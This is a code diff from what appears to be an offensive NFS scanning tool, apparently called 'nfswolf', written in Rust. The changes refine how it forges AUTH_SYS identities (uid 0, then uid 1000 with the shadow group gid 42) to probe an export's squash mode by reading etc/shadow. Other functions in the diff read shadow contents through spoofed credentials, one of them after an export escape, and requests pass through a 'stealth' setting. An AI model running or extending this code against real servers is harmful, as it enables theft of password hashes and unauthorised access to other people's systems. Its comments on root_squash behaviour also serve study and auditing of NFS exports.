@@ -1164,18 +1164,23 @@ enum SquashProbe {
 /// Probe the export's squash mode and write access to classify its `AccessRank`.
 ///
 /// Strategy:
-///   1. Try reading etc/shadow as uid=0/gid=42 (Debian shadow GID). If readable,
-///      the export has no_root_squash (root is not mapped to nobody).
+///   1. Try reading etc/shadow as uid=0/gid=0 with no other groups. If readable,
+///      the export has no_root_squash (root is not mapped to nobody). The probe
+///      must not claim the shadow group: root_squash remaps only uid 0 and gid 0
+///      and keeps every other group (`nfsd_setuser()`), so a squashed root that
+///      claims gid 42 still reads a 0640 root:shadow file.
 ///   2. If ACCES, retry as uid=1000/gid=42. If readable, the export has
 ///      root_squash (root is squashed but regular users are not).
-///   3. If both ACCES, the export has all_squash (every identity is mapped to nobody).
+///   3. If both ACCES, the export has all_squash (every identity is mapped to
+///      nobody), or the shadow file is not group-readable (mode 0000 on RHEL),
+///      which this probe cannot tell apart.
 ///   4. Check write access via NFSv3 ACCESS procedure (MODIFY|EXTEND bits).
 async fn probe_access_rank(tt: &VerifiedTreeTop, addr: SocketAddr, export: &str, stealth: &StealthConfig, nfs_port: u16, globals: &GlobalOpts) -> AccessRank {
     let fh = &tt.candidate.handle;
 
     // Prefer v3 for the squash probe (most capable, has ACCESS procedure)
     if tt.v3_confirmed {
-        let (_, _, v3_root) = make_client_with_hostname(addr, export, 0, 42, &[42], stealth.clone(), &globals.connect_opts(), Some(nfs_port), &globals.hostname);
+        let (_, _, v3_root) = make_client_with_hostname(addr, export, 0, 0, &[], stealth.clone(), &globals.connect_opts(), Some(nfs_port), &globals.hostname);
         stealth.wait().await;
         let root_probe = try_read_file_v3(&v3_root, fh, &["etc", "shadow"]).await;
 
@@ -1214,14 +1219,14 @@ async fn probe_access_rank(tt: &VerifiedTreeTop, addr: SocketAddr, export: &str,
 
     // Fallback: v4 squash probe (read test only; the write check uses NFSv3 ACCESS)
     if tt.v4_confirmed {
-        let v4 = make_v4_pooled_client(addr, export, stealth.clone(), nfs_port, globals);
+        let v4 = make_v4_pooled_client_with_creds(addr, export, stealth.clone(), nfs_port, globals, 0, 0, &[]);
         stealth.wait().await;
         let root_probe = try_read_file_v4(&v4, fh.as_bytes(), &["etc", "shadow"]).await;
         match root_probe {
             SquashProbe::Readable => return AccessRank::NoSquashRw, // conservative: assume rw if no_root_squash
             SquashProbe::Denied => {
                 // Retry as uid=1000 -- need a new client with different creds
-                let v4_user = make_v4_pooled_client_with_creds(addr, export, stealth.clone(), nfs_port, globals, 1000, 42);
+                let v4_user = make_v4_pooled_client_with_creds(addr, export, stealth.clone(), nfs_port, globals, 1000, 42, &[42]);
                 stealth.wait().await;
                 let user_probe = try_read_file_v4(&v4_user, fh.as_bytes(), &["etc", "shadow"]).await;
                 return match user_probe {
@@ -1284,13 +1289,14 @@ async fn check_write_access_v3(client: &Nfs3Client, dir: &FileHandle, stealth: &
 }
 
 /// Build an NFSv4 pooled client with specific uid/gid (for squash probing).
-fn make_v4_pooled_client_with_creds(addr: SocketAddr, export: &str, stealth: StealthConfig, nfs_port: u16, globals: &GlobalOpts, uid: u32, gid: u32) -> crate::proto::nfs4::Nfs4Client {
+fn make_v4_pooled_client_with_creds(addr: SocketAddr, export: &str, stealth: StealthConfig, nfs_port: u16, globals: &GlobalOpts, uid: u32, gid: u32, groups: &[u32]) -> crate::proto::nfs4::Nfs4Client {
     use crate::proto::nfs4::Nfs4Client as PooledNfs4Client;
 
     let pool = Arc::new(ConnectionPool::with_opts(globals.connect_opts()));
     let circuit = Arc::new(CircuitBreaker::default_config());
-    let gids = build_gid_list(gid, &globals.aux_gids);
-    let cred = Credential::Sys(AuthSys::with_groups(uid, gid, &gids, &globals.hostname));
+    // Exactly the identity the probe names: the operator's --aux-gids would
+    // add groups that change what the probe measures.
+    let cred = Credential::Sys(AuthSys::with_groups(uid, gid, groups, &globals.hostname));
     let pool_key = PoolKey { host: addr, export: format!("__v4_access__{export}__{nfs_port}"), uid, gid };
     let transport = PooledTransport::new_direct(pool, pool_key, circuit, stealth, cred, ReconnectStrategy::Persistent, nfs_port);
     PooledNfs4Client::new(transport)
@@ -1484,7 +1490,7 @@ async fn read_shadow_json(annotated: &[AnnotatedTreeTop], addr: SocketAddr, expo
     };
 
     for &(shadow_gid, label) in SHADOW_GIDS {
-        let cred = Credential::Sys(AuthSys::with_groups(0, shadow_gid, &[shadow_gid], "nfswolf"));
+        let cred = Credential::Sys(AuthSys::with_groups(0, shadow_gid, &[shadow_gid], client.machinename()));
         let shadow_client = client.with_credential(cred, 0, shadow_gid);
         if let Ok(chunk) = shadow_client.read_at(&shadow_fh, 0, 65536).await {
             let content = String::from_utf8_lossy(&chunk.data);
@@ -1518,7 +1524,7 @@ async fn try_read_shadow_post_escape(client: &Nfs3Client, root_fh: &FileHandle) 
     };
 
     for &(gid, label) in SHADOW_GIDS {
-        let cred = Credential::Sys(AuthSys::with_groups(0, gid, &[gid], "nfswolf"));
+        let cred = Credential::Sys(AuthSys::with_groups(0, gid, &[gid], client.machinename()));
         let shadow_client = client.with_credential(cred, 0, gid);
         if let Ok(chunk) = shadow_client.read_at(&shadow_fh, 0, 65536).await {
             let content = String::from_utf8_lossy(&chunk.data);
